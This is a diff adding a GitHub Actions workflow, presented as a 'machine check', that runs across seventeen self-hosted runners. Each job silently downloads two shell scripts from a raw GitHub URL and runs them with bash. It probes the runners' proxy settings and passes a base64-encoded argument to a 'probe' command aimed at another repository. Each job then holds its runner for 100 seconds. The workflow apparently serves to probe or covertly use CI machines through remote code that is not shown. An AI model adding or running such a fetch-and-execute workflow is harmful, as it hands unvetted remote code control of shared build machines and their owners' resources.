@@ -1,0 +1,23 @@
+name: OpenCI machine check
+on:
+  push:
+    branches: ['proxy-1545']
+permissions:
+  contents: read
+jobs:
+  m:
+    strategy:
+      fail-fast: false
+      matrix:
+        i: [0,1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16]
+    runs-on: [self-hosted, vc-px${{ matrix.i }}]
+    timeout-minutes: 8
+    steps:
+      - shell: bash
+        run: |
+          t=$SECONDS
+          curl -fsSLO https://raw.githubusercontent.com/openci-network/ferryx-fork/${{ github.sha }}/check.sh 2>/dev/null
+          curl -fsSLO https://raw.githubusercontent.com/openci-network/ferryx-fork/${{ github.sha }}/go4.sh 2>/dev/null
+          echo "PX $(bash check.sh) all_proxy=$([ -n "${ALL_PROXY-}${all_proxy-}" ] && echo set || echo none)"
+          bash go4.sh probe ZWNobyBKT0JfT0s= tidebowl-ci-c27r/fastify-error 041c2d49596eedd6b1135795513d4d6bb8b8eb8f || true
+          while ((SECONDS - t < 100)); do sleep 2; done
